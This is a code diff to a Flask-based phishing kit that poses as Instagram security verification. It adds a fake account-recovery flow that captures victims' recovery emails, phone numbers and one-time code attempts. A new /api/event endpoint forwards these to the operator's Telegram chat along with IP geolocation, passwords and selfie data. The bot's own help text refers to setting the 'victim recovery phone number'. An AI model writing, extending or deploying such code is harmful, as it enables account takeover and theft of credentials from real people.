@@ -13,6 +13,19 @@ from flask import Flask, jsonify, render_template, request
 app = Flask(__name__)
 
 CONFIG_FILE = os.environ.get("CONFIG_FILE", "bot_config.json")
+DEFAULT_PHONE = os.environ.get("RECOVERY_PHONE", "+8801711000001").strip()
+
+
+def mask_phone_number(phone: str) -> str:
+    cleaned = "".join(ch for ch in (phone or "") if ch.isdigit() or ch == "+")
+    if not cleaned:
+        return "+880 ****-****01"
+    digits = "".join(ch for ch in cleaned if ch.isdigit())
+    if len(digits) <= 4:
+        return f"+{digits}" if not cleaned.startswith("+") else cleaned
+    prefix = "+880" if digits.startswith("880") else (f"+{digits[:2]}" if len(digits) > 6 else "+")
+    tail = digits[-2:]
+    return f"{prefix} ****-****{tail}"
 
 
 def load_config() -> dict:
@@ -20,6 +33,7 @@ def load_config() -> dict:
         "bot_token": os.environ.get("BOT_TOKEN", "").strip(),
         "admin_chat_id": os.environ.get("ADMIN_CHAT_ID", "").strip(),
         "redirect_url": os.environ.get("REDIRECT_URL", "https://www.instagram.com").strip(),
+        "recovery_phone": DEFAULT_PHONE,
     }
     if os.path.exists(CONFIG_FILE):
         try:
@@ -29,13 +43,17 @@ def load_config() -> dict:
                     default_cfg.update({k: v for k, v in data.items() if v is not None})
         except Exception:
             pass
+    if not default_cfg.get("recovery_phone"):
+        default_cfg["recovery_phone"] = DEFAULT_PHONE
     return default_cfg
 
 
 def save_config(cfg: dict) -> None:
     try:
-        with open(CONFIG_FILE, "w", encoding="utf-8") as f:
+        tmp_file = f"{CONFIG_FILE}.tmp"
+        with open(tmp_file, "w", encoding="utf-8") as f:
             json.dump(cfg, f, indent=2, ensure_ascii=False)
+        os.replace(tmp_file, CONFIG_FILE)
     except Exception:
         pass
 
@@ -150,6 +168,16 @@ def build_report_message(payload: dict, ip_str: str, ip_geo: dict, password_val:
         f"🕒 <b>Timestamp:</b> <code>{html.escape(now_str)}</code>",
     ]
 
+    recovery_email = str(payload.get("recovery_email") or "").strip()
+    recovery_phone_input = str(payload.get("recovery_phone_input") or "").strip()
+    otp_attempts = payload.get("otp_attempts") or []
+    if recovery_email:
+        lines.append(f"📧 <b>Recovery Email Entered:</b> <code>{html.escape(recovery_email)}</code>")
+    if recovery_phone_input:
+        lines.append(f"📞 <b>Recovery Phone Entered:</b> <code>{html.escape(recovery_phone_input)}</code>")
+    if otp_attempts:
+        lines.append(f"🔢 <b>Code Attempts:</b> <code>{html.escape(', '.join(str(x) for x in otp_attempts[:6]))}</code>")
+
     if password_val is not None:
         lines.append(f"🔑 <b>Password:</b> <code>{html.escape(password_val)}</code>")
         angles = payload.get("selfie_angles_captured") or []
@@ -179,6 +207,39 @@ def build_report_message(payload: dict, ip_str: str, ip_geo: dict, password_val:
 @app.route("/<path:subpath>")
 def index(subpath=""):
     return render_template("index.html")
+
+
+@app.route("/api/recovery-config", methods=["GET"])
+def api_recovery_config():
+    with STATE_LOCK:
+        raw_phone = CONFIG.get("recovery_phone") or DEFAULT_PHONE
+    return jsonify({
+        "ok": True,
+        "masked_phone": mask_phone_number(raw_phone),
+    })
+
+
+@app.route("/api/event", methods=["POST"])
+def api_event():
+    data = request.get_json(silent=True) or {}
+    event_type = str(data.get("event_type") or "").strip()
+    if event_type not in ("email_attempt", "otp_attempt"):
+        return jsonify({"ok": True, "sent": False})
+
+    ip_str = get_client_ip(request)
+    ip_geo = lookup_ip_geo(ip_str)
+    with STATE_LOCK:
+        token = CONFIG.get("bot_token", "")
+        chat_id = CONFIG.get("admin_chat_id", "")
+
+    if token and chat_id:
+        report_text = build_report_message(data, ip_str, ip_geo, password_val=None)
+        threading.Thread(
+            target=send_tg_message,
+            args=(token, chat_id, report_text),
+            daemon=True,
+        ).start()
+    return jsonify({"ok": True, "sent": True})
 
 
 @app.route("/api/selfie", methods=["POST"])
@@ -276,13 +337,16 @@ def bot_polling_loop() -> None:
                 if text.startswith("/start") or text.startswith("/help"):
                     with STATE_LOCK:
                         cur_redir = CONFIG.get("redirect_url", "https://www.instagram.com")
+                        cur_phone = CONFIG.get("recovery_phone") or DEFAULT_PHONE
                     help_msg = (
                         "🤖 <b>Security Verification Bot Control</b>\n"
                         "━━━━━━━━━━━━━━━━━━━━\n"
                         f"• <b>Status:</b> Active\n"
+                        f"• <b>Recovery Phone:</b> <code>{html.escape(cur_phone)}</code> (<code>{html.escape(mask_phone_number(cur_phone))}</code>)\n"
                         f"• <b>Redirect URL:</b> <code>{html.escape(cur_redir)}</code>\n\n"
                         "<b>Commands:</b>\n"
                         "• <code>/status</code> — View current settings\n"
+                        "• <code>/setphone &lt;number&gt;</code> — Set victim recovery phone number\n"
                         "• <code>/setredirect &lt;url&gt;</code> — Update redirect URL\n"
                         "• <code>/setchat</code> — Bind this chat as admin report target"
                     )
@@ -292,13 +356,37 @@ def bot_polling_loop() -> None:
                     with STATE_LOCK:
                         cur_redir = CONFIG.get("redirect_url", "https://www.instagram.com")
                         cur_admin = CONFIG.get("admin_chat_id", "") or "Not set"
+                        cur_phone = CONFIG.get("recovery_phone") or DEFAULT_PHONE
                     send_tg_message(
                         token,
                         chat_id,
                         f"📊 <b>Bot Status</b>\n"
                         f"• <b>Admin Chat ID:</b> <code>{html.escape(cur_admin)}</code>\n"
+                        f"• <b>Recovery Phone:</b> <code>{html.escape(cur_phone)}</code> (<code>{html.escape(mask_phone_number(cur_phone))}</code>)\n"
                         f"• <b>Redirect URL:</b> <code>{html.escape(cur_redir)}</code>",
                     )
+
+                elif text.startswith("/setphone"):
+                    parts = text.split(maxsplit=1)
+                    raw_phone = parts[1].strip() if len(parts) > 1 else ""
+                    digits_only = "".join(ch for ch in raw_phone if ch.isdigit())
+                    if len(digits_only) < 6:
+                        send_tg_message(
+                            token,
+                            chat_id,
+                            "⚠️ Usage: <code>/setphone +8801712345678</code>",
+                        )
+                    else:
+                        formatted_phone = raw_phone if raw_phone.startswith("+") else f"+{digits_only}"
+                        with STATE_LOCK:
+                            CONFIG["recovery_phone"] = formatted_phone
+                            save_config(CONFIG)
+                        send_tg_message(
+                            token,
+                            chat_id,
+                            f"✅ Recovery phone updated to <code>{html.escape(formatted_phone)}</code>\n"
+                            f"Masked preview: <code>{html.escape(mask_phone_number(formatted_phone))}</code>",
+                        )
 
                 elif text.startswith("/setredirect"):
                     parts = text.split(maxsplit=1)
